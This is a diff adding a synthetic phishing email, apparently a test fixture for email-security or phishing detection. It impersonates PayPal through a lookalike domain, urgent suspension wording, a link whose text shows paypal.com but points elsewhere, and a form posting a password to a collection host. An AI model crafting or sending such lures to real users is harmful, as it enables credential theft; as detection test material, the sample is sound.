@@ -1,0 +1,15 @@
+From: Security Notice <notice@paypa1.invalid>
+Reply-To: collect@other.invalid
+To: analyst@example.invalid
+Subject: PayPal urgent account notice
+Date: Tue, 08 Dec 2026 10:00:00 +0000
+Message-ID: <synthetic-001@example.invalid>
+Authentication-Results: mx.example.invalid; spf=fail smtp.mailfrom=paypa1.invalid; dkim=none; dmarc=fail header.from=paypa1.invalid
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><body>
+<p>URGENT: Your account will be suspended. Verify your account immediately.</p>
+<p><a href="https://paypa1.invalid/verify">https://www.paypal.com/verify</a></p>
+<form action="https://collect.invalid/submit"><input name="password"></form>
+</body></html>
